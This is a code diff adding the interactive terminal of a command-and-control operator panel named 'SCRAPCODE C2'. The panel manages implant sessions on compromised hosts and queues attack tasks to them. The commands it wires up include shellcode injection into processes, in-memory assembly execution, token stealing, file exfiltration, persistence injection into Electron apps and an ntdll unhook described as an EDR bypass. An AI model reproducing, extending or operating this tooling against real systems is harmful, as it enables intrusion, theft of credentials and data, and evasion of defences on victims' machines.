+        termPrintHtml('<span class="term-header">  SCRAPCODE C2 // Interactive Terminal</span>');
+        termPrintHtml('<span class="term-header">============================================</span>');
+        termPrint('Type "help" for commands. "sessions" to list implants.', 'term-info');
+        termPrint('', 'term-info');
+        termUpdatePrompt();
+    }
+
+    function termUpdatePrompt() {
+        var prompt = document.getElementById('terminal-prompt');
+        var label = document.getElementById('terminal-session-label');
+        if (!prompt || !label) return;
+        if (selectedId) {
+            var shortId = selectedId.substring(0, 8);
+            prompt.innerHTML = '<span style="color:#8b0000">[</span><span style="color:#cc4444">' + esc(shortId) + '</span><span style="color:#8b0000">]&gt;</span>';
+            var hostname = '';
+            for (var i = 0; i < sessions.length; i++) {
+                if (sessions[i].id === selectedId) {
+                    hostname = sessions[i].hostname;
+                    break;
+                }
+            }
+            label.textContent = hostname ? shortId + ' @ ' + hostname : shortId;
+        } else {
+            prompt.innerHTML = '<span style="color:#8b0000">scrapcode&gt;</span>';
+            label.textContent = 'no session';
+        }
+    }
+
+    function termHandleKey(e) {
+        if (e.key === 'Tab') {
+            e.preventDefault();
+            termTabComplete(e.target);
+            return;
+        }
+        // Reset tab state on any other key
+        tabCompletions = [];
+        tabIndex = -1;
+
+        if (e.key === 'Enter') {
+            var input = e.target;
+            var cmd = input.value.trim();
+            if (cmd) {
+                termHistory.push(cmd);
+                termHistoryIdx = termHistory.length;
+                termPrintCmd(cmd);
+                termExec(cmd);
+            }
+            input.value = '';
+        } else if (e.key === 'ArrowUp') {
+            e.preventDefault();
+            if (termHistory.length > 0 && termHistoryIdx > 0) {
+                termHistoryIdx--;
+                e.target.value = termHistory[termHistoryIdx];
+            }
+        } else if (e.key === 'ArrowDown') {
+            e.preventDefault();
+            if (termHistoryIdx < termHistory.length - 1) {
+                termHistoryIdx++;
+                e.target.value = termHistory[termHistoryIdx];
+            } else {
+                termHistoryIdx = termHistory.length;
+                e.target.value = '';
+            }
+        } else if (e.key === 'l' && e.ctrlKey) {
+            e.preventDefault();
+            document.getElementById('terminal-output').innerHTML = '';
+        } else if (e.key === 'Escape') {
+            e.target.blur();
+        }
+    }
+
+    function termTabComplete(input) {
+        var val = input.value;
+        var lower = val.toLowerCase();
+
+        // Tab-complete session IDs for use/interact commands
+        var useMatch = lower.match(/^(use|interact)\s+(.*)/);
+        if (useMatch) {
+            var cmd = useMatch[1];
+            var partial = useMatch[2];
+
+            if (tabCompletions.length === 0 || tabPrefix !== partial) {
+                tabPrefix = partial;
+                tabIndex = -1;
+                tabCompletions = [];
+                for (var i = 0; i < sessions.length; i++) {
+                    var s = sessions[i];
+                    if (!partial || s.short_id.toLowerCase().indexOf(partial) === 0 ||
+                        s.hostname.toLowerCase().indexOf(partial) !== -1 ||
+                        s.id.toLowerCase().indexOf(partial) === 0) {
+                        tabCompletions.push(s.short_id);
+                    }
+                }
+            }
+
+            if (tabCompletions.length > 0) {
+                tabIndex = (tabIndex + 1) % tabCompletions.length;
+                input.value = cmd + ' ' + tabCompletions[tabIndex];
+            }
+            return;
+        }
+
+        // Tab-complete command names at the start of input
+        if (tabCompletions.length === 0 || tabPrefix !== lower) {
+            tabPrefix = lower;
+            tabIndex = -1;
+            var cmds = ['help','sessions','use','back','info','sitrep','whoami','ps','netstat',
+                'env','domaininfo','ls','download','upload','upload-file','reg','sleep',
+                'electron-scan','electron-exec','electron-inject','electron-remove',
+                'shinject','spawninject','execute-assembly','bof','steal-token','make-token',
+                'rev2self','unhook','results','clear','exit'];
+            tabCompletions = cmds.filter(function(c) { return c.indexOf(lower) === 0; });
+        }
+
+        if (tabCompletions.length > 0) {
+            tabIndex = (tabIndex + 1) % tabCompletions.length;
+            input.value = tabCompletions[tabIndex];
+        }
+    }
+
+    function termPrint(text, cls) {
+        var output = document.getElementById('terminal-output');
+        var div = document.createElement('div');
+        div.className = 'term-line';
+        var span = document.createElement('span');
+        span.className = cls || 'term-output';
+        span.textContent = text;
+        div.appendChild(span);
+        output.appendChild(div);
+        output.scrollTop = output.scrollHeight;
+    }
+
+    function termPrintHtml(html) {
+        var output = document.getElementById('terminal-output');
+        var div = document.createElement('div');
+        div.className = 'term-line';
+        div.innerHTML = html;
+        output.appendChild(div);
+        output.scrollTop = output.scrollHeight;
+    }
+
+    function termPrintCmd(cmd) {
+        var shortId = selectedId ? selectedId.substring(0, 8) : 'scrapcode';
+        var promptStr = selectedId ? '[' + shortId + ']> ' : 'scrapcode> ';
+        termPrintHtml('<span class="term-prompt">' + esc(promptStr) + '</span><span class="term-cmd">' + esc(cmd) + '</span>');
+    }
+
+    function termParseArgs(input) {
+        var args = [];
+        var current = '';
+        var inQuote = false;
+        var quoteChar = '';
+        for (var i = 0; i < input.length; i++) {
+            var c = input[i];
+            if (inQuote) {
+                if (c === quoteChar) {
+                    inQuote = false;
+                } else {
+                    current += c;
+                }
+            } else if (c === '"' || c === "'") {
+                inQuote = true;
+                quoteChar = c;
+            } else if (c === ' ' || c === '\t') {
+                if (current.length > 0) {
+                    args.push(current);
+                    current = '';
+                }
+            } else {
+                current += c;
+            }
+        }
+        if (current.length > 0) args.push(current);
+        return args;
+    }
+
+    function termExec(input) {
+        var parts = termParseArgs(input);
+        if (parts.length === 0) return;
+
+        var cmd = parts[0].toLowerCase();
+        var args = parts.slice(1);
+
+        switch (cmd) {
+            case 'help': case '?':
+                termShowHelp();
+                break;
+            case 'clear': case 'cls':
+                document.getElementById('terminal-output').innerHTML = '';
+                break;
+            case 'sessions': case 'list':
+                termShowSessions();
+                break;
+            case 'use': case 'interact':
+                termUseSession(args.join(' '));
+                break;
+            case 'back': case 'deselect':
+                termDeselectSession();
+                break;
+            case 'info':
+                termShowSessionInfo();
+                break;
+            case 'sitrep':
+                termSendTask('SitRep');
+                break;
+            case 'whoami':
+                termSendTask('Whoami');
+                break;
+            case 'ps':
+                termSendTask('ListProcesses');
+                break;
+            case 'netstat':
+                termSendTask('ListConnections');
+                break;
+            case 'env':
+                termSendTask('EnvVars');
+                break;
+            case 'domaininfo': case 'domain':
+                termSendTask('DomainInfo');
+                break;
+            case 'ls': case 'dir':
+                termSendTask('ListDir', { path: args.join(' ') || '.' });
+                break;
+            case 'download': case 'dl':
+                if (!args[0]) { termPrint('Usage: download <path>', 'term-error'); return; }
+                termSendTask('Download', { path: args.join(' ') });
+                break;
+            case 'upload': case 'ul':
+                if (!args[0] || !args[1]) { termPrint('Usage: upload <remote_path> <base64_data>', 'term-error'); return; }
+                termSendTask('Upload', { path: args[0], data: args[1] });
+                break;
+            case 'upload-file':
+                if (!args[0]) { termPrint('Usage: upload-file <remote_path>', 'term-error'); return; }
+                termUploadFile(args.join(' '));
+                break;
+            case 'reg':
+                if (!args[0] || !args[1]) { termPrint('Usage: reg <hive> <path> [value]', 'term-error'); return; }
+                var regP = { hive: args[0], path: args[1] };
+                if (args[2]) regP.value = args[2];
+                termSendTask('RegQuery', regP);
+                break;
+            case 'sleep':
+                var sS = parseInt(args[0]);
+                if (isNaN(sS) || sS < 1) { termPrint('Usage: sleep <seconds> [jitter]', 'term-error'); return; }
+                var jV = args[1] ? parseFloat(args[1]) : 0.2;
+                if (isNaN(jV)) jV = 0.2;
+                termSendTask('Sleep', { interval_secs: sS, jitter: jV });
+                break;
+            case 'electron-scan':
+                termSendTask('ElectronScan');
+                break;
+            case 'electron-exec':
+                if (!args[0] || !args[1]) { termPrint('Usage: electron-exec <exe_path> <js_payload>', 'term-error'); return; }
+                termSendTask('ElectronExec', { exe_path: args[0], js_payload: args.slice(1).join(' ') });
+                break;
+            case 'electron-inject':
+                if (!args[0]) { termPrint('Usage: electron-inject <app_dir>', 'term-error'); return; }
+                termSendTask('ElectronInject', { app_dir: args.join(' ') });
+                break;
+            case 'electron-remove':
+                if (!args[0]) { termPrint('Usage: electron-remove <app_dir>', 'term-error'); return; }
+                termSendTask('ElectronRemove', { app_dir: args.join(' ') });
+                break;
+            case 'bof':
+                if (!args[0]) { termPrint('Usage: bof <base64_data> [args]', 'term-error'); return; }
+                termSendTask('RunBof', { bof_data: args[0], args: args.slice(1).join(' ') });
+                break;
+            case 'shinject':
+                if (!args[0] || !args[1]) { termPrint('Usage: shinject <pid> <shellcode_b64>', 'term-error'); return; }
+                var shPid = parseInt(args[0]);
+                if (isNaN(shPid)) { termPrint('PID must be a number', 'term-error'); return; }
+                termSendTask('Shinject', { pid: shPid, shellcode: args[1] });
+                break;
+            case 'spawninject':
+                if (!args[0]) { termPrint('Usage: spawninject <shellcode_b64> [target]', 'term-error'); return; }
+                var spP = { shellcode: args[0] };
+                if (args[1]) spP.target = args[1];
+                termSendTask('SpawnInject', spP);
+                break;
+            case 'execute-assembly': case 'exec-assembly':
+                if (!args[0]) { termPrint('Usage: execute-assembly <assembly_b64> [args] [runtime]', 'term-error'); return; }
+                var eaP = { assembly: args[0] };
+                if (args[1]) eaP.args = args[1];
+                if (args[2]) eaP.runtime = args[2];
+                termSendTask('ExecuteAssembly', eaP);
+                break;
+            case 'steal-token':
+                if (!args[0]) { termPrint('Usage: steal-token <pid>', 'term-error'); return; }
+                var stP = parseInt(args[0]);
+                if (isNaN(stP)) { termPrint('PID must be a number', 'term-error'); return; }
+                termSendTask('StealToken', { pid: stP });
+                break;
+            case 'make-token':
+                if (!args[0] || !args[1] || !args[2]) { termPrint('Usage: make-token <domain> <user> <password>', 'term-error'); return; }
+                termSendTask('MakeToken', { domain: args[0], user: args[1], password: args[2] });
+                break;
+            case 'rev2self':
+                termSendTask('Rev2Self');
+                break;
+            case 'unhook':
+                termSendTask('Unhook');
+                break;
+            case 'exit': case 'kill':
+                if (!selectedId) { termPrint('No session selected', 'term-error'); return; }
+                termPrint('Sending exit command...', 'term-info');
+                termSendTask('Exit');
+                break;
+            case 'results':
+                termFetchResults();
+                break;
+            default:
+                termPrint('Unknown command: ' + cmd + '. Type "help" for commands.', 'term-error');
+                break;
+        }
+    }
+
+    function termShowHelp() {
+        var sections = [
+            ['SESSION MANAGEMENT', [
+                ['sessions, list', 'List all active sessions'],
+                ['use <id>', 'Select session (prefix match on ID or hostname)'],
+                ['interact <id>', 'Alias for use'],
+                ['back', 'Deselect current session'],
+                ['info', 'Show current session details'],
+            ]],
+            ['RECONNAISSANCE', [
+                ['sitrep', 'Full host recon / situational awareness'],
+                ['whoami', 'Current user and token information'],
+                ['ps', 'List running processes'],
+                ['netstat', 'List network connections'],
+                ['env', 'List environment variables'],
+                ['domaininfo', 'Domain / Active Directory info'],
+            ]],
+            ['FILE SYSTEM', [
+                ['ls [path]', 'List directory (default: current dir)'],
+                ['download <path>', 'Download file from target'],
+                ['upload <path> <b64>', 'Upload base64 data to remote path'],
+                ['upload-file <path>', 'Upload local file (opens file picker)'],
+            ]],
+            ['REGISTRY', [
+                ['reg <hive> <path> [value]', 'Query Windows registry'],
+            ]],
+            ['ELECTRON', [
+                ['electron-scan', 'Scan for Electron applications'],
+                ['electron-exec <exe> <js>', 'Execute JS in Electron app'],
+                ['electron-inject <dir>', 'Inject persistence into Electron app'],
+                ['electron-remove <dir>', 'Remove Electron injection'],
+            ]],
+            ['POST-EXPLOITATION', [
+                ['shinject <pid> <sc_b64>', 'Inject shellcode into PID'],
+                ['spawninject <sc_b64> [tgt]', 'Spawn process + inject shellcode'],
+                ['execute-assembly <b64> [args] [rt]', 'Execute .NET assembly in memory'],
+                ['bof <b64> [args]', 'Run Beacon Object File'],
+            ]],
+            ['TOKEN MANIPULATION', [
+                ['steal-token <pid>', 'Steal token from process'],
+                ['make-token <dom> <usr> <pw>', 'Create token with credentials'],
+                ['rev2self', 'Revert to original token'],
+            ]],
+            ['EVASION', [
+                ['unhook', 'Unhook ntdll (EDR bypass)'],
+            ]],
+            ['CONFIG', [
+                ['sleep <secs> [jitter]', 'Set beacon sleep interval'],
+            ]],
+            ['TERMINAL', [
+                ['results', 'Fetch and display all task results'],
+                ['clear, cls', 'Clear terminal output'],
+                ['help', 'Show this help message'],
+                ['exit, kill', 'Kill the implant (irreversible!)'],
+            ]],
+        ];
+
+        termPrint('', 'term-info');
+        termPrintHtml('<span class="term-header">==[ SCRAPCODE C2 COMMAND REFERENCE ]========================</span>');
+        termPrint('', 'term-info');
+
+        for (var s = 0; s < sections.length; s++) {
+            var sec = sections[s];
+            termPrintHtml('<span class="term-header">  ' + esc(sec[0]) + '</span>');
+            for (var c = 0; c < sec[1].length; c++) {
+                var row = sec[1][c];
+                var padded = row[0];
+                while (padded.length < 38) padded += ' ';
+                termPrintHtml('    <span class="term-highlight">' + esc(padded) + '</span> <span class="term-info">' + esc(row[1]) + '</span>');
+            }
+            termPrint('', 'term-info');
+        }
+        termPrintHtml('<span class="term-info">  Keyboard: Up/Down = history, Ctrl+L = clear, Ctrl+` = toggle terminal</span>');
+        termPrint('', 'term-info');
+    }
+
+    function termShowSessions() {
+        if (sessions.length === 0) {
+            termPrint('No active sessions. Waiting for callbacks...', 'term-info');
+            return;
+        }
+
+        termPrint('', 'term-info');
+        var hdr = '  ID        HOSTNAME             USER                     INTEGRITY  LAST SEEN  SLEEP';
+        termPrintHtml('<span class="term-table-header">' + esc(hdr) + '</span>');
+        termPrintHtml('<span class="term-table-header">  ' + Array(hdr.length).join('─') + '</span>');
+
+        var sorted = sessions.slice().sort(function(a, b) { return a.last_seen_secs - b.last_seen_secs; });
+
+        for (var i = 0; i < sorted.length; i++) {
+            var s = sorted[i];
+            var marker = s.last_seen_secs < (s.sleep_interval || 10) * 3 ? '*' : ' ';
+            var line = marker + ' ' + s.short_id + '  ' +
+                termPad(s.hostname, 20) + ' ' +
+                termPad((s.domain ? s.domain + '\\' : '') + s.username, 24) + ' ' +
+                termPad(s.integrity, 10) + ' ' +
+                termPad(formatAge(s.last_seen_secs), 10) + ' ' +
+                s.sleep_interval + 's';
+
+            if (s.id === selectedId) {
+                termPrintHtml('<span class="term-success">' + esc(line) + '</span>');
+            } else {
+                termPrint(line, 'term-output');
+            }
+        }
+        termPrint('', 'term-info');
+        termPrint('  ' + sessions.length + ' session(s). * = alive. Green = selected.', 'term-info');
+    }
+
+    function termPad(str, len) {
+        str = str || '';
+        if (str.length > len) return str.substring(0, len - 1) + '…';
+        while (str.length < len) str += ' ';
+        return str;
+    }
+
+    function termUseSession(query) {
+        if (!query) {
+            termPrint('Usage: use <session_id or hostname>', 'term-error');
+            return;
+        }
+
+        var q = query.toLowerCase();
+        var matches = [];
+
+        for (var i = 0; i < sessions.length; i++) {
+            var s = sessions[i];
+            if (s.id.toLowerCase() === q || s.short_id.toLowerCase() === q) {
+                matches = [s];
+                break;
+            }
+            if (s.id.toLowerCase().indexOf(q) === 0 ||
+                s.short_id.toLowerCase().indexOf(q) === 0 ||
+                s.hostname.toLowerCase().indexOf(q) !== -1) {
+                matches.push(s);
+            }
+        }
+
+        if (matches.length === 0) {
+            termPrint('No session matches "' + query + '"', 'term-error');
+        } else if (matches.length > 1) {
+            termPrint('Ambiguous -- multiple matches:', 'term-error');
+            for (var j = 0; j < matches.length; j++) {
+                termPrint('  ' + matches[j].short_id + '  ' + matches[j].hostname + '  ' + matches[j].username, 'term-info');
+            }
+        } else {
+            var sess = matches[0];
+            termPrint('', 'term-info');
+            termPrintHtml('<span class="term-header">────────────────────────────────────────────</span>');
+            termPrintHtml('<span class="term-header">  SESSION: ' + esc(sess.short_id) + ' @ ' + esc(sess.hostname) + '</span>');
+            termPrintHtml('<span class="term-header">────────────────────────────────────────────</span>');
+            window._selectSession(sess.id);
+            termPrint('Session: ' + sess.short_id + ' @ ' + sess.hostname + ' (' + (sess.domain ? sess.domain + '\\' : '') + sess.username + ')', 'term-success');
+        }
+    }
+
+    function termDeselectSession() {
+        if (!selectedId) {
+            termPrint('No session selected.', 'term-info');
+            return;
+        }
+        deselectSession();
+        termUpdatePrompt();
+        termPrint('Session deselected.', 'term-info');
+    }
+
+    function termShowSessionInfo() {
+        if (!selectedId) {
+            termPrint('No session selected. Use "use <id>" first.', 'term-error');
+            return;
+        }
+        var s = null;
+        for (var i = 0; i < sessions.length; i++) {
+            if (sessions[i].id === selectedId) { s = sessions[i]; break; }
+        }
+        if (!s) {
+            termPrint('Session not found.', 'term-error');
+            return;
+        }
+
+        termPrint('', 'term-info');
+        termPrintHtml('<span class="term-header">==[ SESSION ' + esc(s.short_id) + ' ]==============================</span>');
+        var fields = [
+            ['Session ID', s.id],
+            ['Hostname', s.hostname],
+            ['Username', (s.domain ? s.domain + '\\' : '') + s.username],
+            ['OS', s.os_version],
+            ['Arch', s.arch],
+            ['Integrity', s.integrity],
+            ['Process', s.process_name + ' (PID ' + s.pid + ')'],
+            ['Internal IPs', s.internal_ips.join(', ') || 'n/a'],
+            ['AV/EDR', s.av_edr.length > 0 ? s.av_edr.join(', ') : 'none detected'],
+            ['Sleep', s.sleep_interval + 's +/- ' + Math.round(s.jitter * 100) + '%'],
+            ['First Seen', s.first_seen || 'n/a'],
+            ['Last Seen', formatAge(s.last_seen_secs)],
+            ['Pending', String(s.pending_tasks)],
+        ];
+        for (var f = 0; f < fields.length; f++) {
+            var label = fields[f][0];
+            while (label.length < 14) label += ' ';
+            termPrintHtml('  <span class="term-highlight">' + esc(label) + '</span> <span class="term-output">' + esc(String(fields[f][1])) + '</span>');
+        }
+        termPrint('', 'term-info');
+    }
+
+    async function termSendTask(op, params) {
+        if (!selectedId) {
+            termPrint('No session selected. Use "use <id>" first.', 'term-error');
+            return;
+        }
+
+        var body = Object.assign({ op: op }, params || {});
+        try {
+            var resp = await fetch(API + '/admin/task/' + selectedId, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(body)
+            });
+
+            if (resp.ok) {
+                var data = await resp.json();
+                termPrint('Queued: ' + op + ' [' + data.short_id + ']', 'term-success');
+                termPrint('Waiting for result...', 'term-info');
+                termStartPolling(data.task_id);
+            } else if (resp.status === 404) {
+                termPrint('Session not found.', 'term-error');
+            } else if (resp.status === 422) {
+                termPrint('Invalid parameters for ' + op, 'term-error');
+            } else {
+                termPrint('Error: HTTP ' + resp.status, 'term-error');
+            }
+        } catch (e) {
+            termPrint('Network error: ' + e.message, 'term-error');
+        }
+    }
+
+    function termStartPolling(taskId) {
+        termStopPolling();
+        termWaitingTaskId = taskId;
+        var polls = 0;
+
+        termPollInterval = setInterval(async function() {
+            polls++;
+            if (polls > 30) {
+                termPrint('Poll timeout. Use "results" to check manually.', 'term-info');
+                termStopPolling();
+                return;
+            }
+            if (!selectedId) { termStopPolling(); return; }
+
+            try {
+                var resp = await fetch(API + '/admin/results/' + selectedId);
+                if (!resp.ok) return;
+                var results = await resp.json();
+                renderResults(results);
+
+                for (var i = 0; i < results.length; i++) {
+                    if (results[i].task_id === termWaitingTaskId) {
+                        termDisplayResult(results[i]);
+                        termStopPolling();
+                        return;
+                    }
+                }
+            } catch (e) { /* retry */ }
+        }, 2000);
+    }
+
+    function termStopPolling() {
+        if (termPollInterval) {
+            clearInterval(termPollInterval);
+            termPollInterval = null;
+        }
+        termWaitingTaskId = null;
+    }
+
+    function termDisplayResult(r) {
+        termPrint('', 'term-info');
+        var sCls = r.success ? 'term-success' : 'term-error';
+        var sTxt = r.success ? 'OK' : 'FAIL';
+        termPrintHtml('<span class="' + sCls + '">[' + sTxt + ']</span> <span class="term-highlight">Task ' + esc(r.short_id) + '</span>');
+        if (r.output) {
+            var lines = r.output.split('\n');
+            for (var i = 0; i < lines.length; i++) {
+                termPrint(lines[i], 'term-output');
+            }
+        }
+        termPrint('', 'term-info');
+    }
+
+    async function termFetchResults() {
+        if (!selectedId) {
+            termPrint('No session selected. Use "use <id>" first.', 'term-error');
+            return;
+        }
+        try {
+            var resp = await fetch(API + '/admin/results/' + selectedId);
+            if (!resp.ok) {
+                termPrint('Error: HTTP ' + resp.status, 'term-error');
+                return;
+            }
+            var results = await resp.json();
+            if (results.length === 0) {
+                termPrint('No results for this session.', 'term-info');
+                return;
+            }
+            termPrintHtml('<span class="term-header">==[ ' + results.length + ' result(s) ]==============================</span>');
+            for (var i = 0; i < results.length; i++) {
+                termDisplayResult(results[i]);
+            }
+        } catch (e) {
+            termPrint('Network error: ' + e.message, 'term-error');
+        }
+    }
+
+    function termUploadFile(remotePath) {
+        if (!selectedId) {
+            termPrint('No session selected.', 'term-error');
+            return;
+        }
+        var inp = document.createElement('input');
+        inp.type = 'file';
+        inp.onchange = function() {
+            if (!inp.files || !inp.files.length) return;
+            var file = inp.files[0];
+            termPrint('Reading ' + file.name + ' (' + file.size + ' bytes)...', 'term-info');
+            var reader = new FileReader();
+            reader.onload = function(e) {
+                var bytes = new Uint8Array(e.target.result);
+                var binary = '';
+                for (var i = 0; i < bytes.byteLength; i++) {
+                    binary += String.fromCharCode(bytes[i]);
+                }
+                termSendTask('Upload', { path: remotePath, data: btoa(binary) });
+            };
+            reader.readAsArrayBuffer(file);
+        };
+        inp.click();
+    }
+
+    window._toggleTerminal = function() {
+        var wrapper = document.getElementById('terminal-wrapper');
+        var btn = document.getElementById('terminal-toggle-btn');
+        termCollapsed = !termCollapsed;
+        if (termCollapsed) {
+            wrapper.classList.add('collapsed');
+            btn.textContent = '[ + ]';
+        } else {
+            wrapper.classList.remove('collapsed');
+            btn.textContent = '[ - ]';
+            document.getElementById('terminal-input').focus();
+        }
+    };
+
+    // ── Init & Refresh ──────────────────────────────────
+
+    fetchSessions();
+    termInit();
+
+    // Generate favicon from inline Chaos Star SVG
+    (function() {
+        var svg = document.querySelector('.logo-svg');
+        if (svg) {
+            var s = new XMLSerializer().serializeToString(svg);
+            var link = document.createElement('link');
+            link.rel = 'icon';
+            link.type = 'image/svg+xml';
+            link.href = 'data:image/svg+xml;charset=utf-8,' + encodeURIComponent(s);
+            document.head.appendChild(link);
+        }
+    })();
+
+    setInterval(function() {
+        fetchSessions();
+        if (selectedId) {
+            for (var i = 0; i < sessions.length; i++) {
+                if (sessions[i].id === selectedId) {
+                    renderDetails(sessions[i]);
+                    updateResultsTitle(sessions[i]);
+                    break;
+                }
+            }
+        }
+    }, 3000);
+
+    setInterval(function() {
+        if (selectedId) fetchResults();
+    }, 3000);
+})();
+</script>
+</body>
+</html>
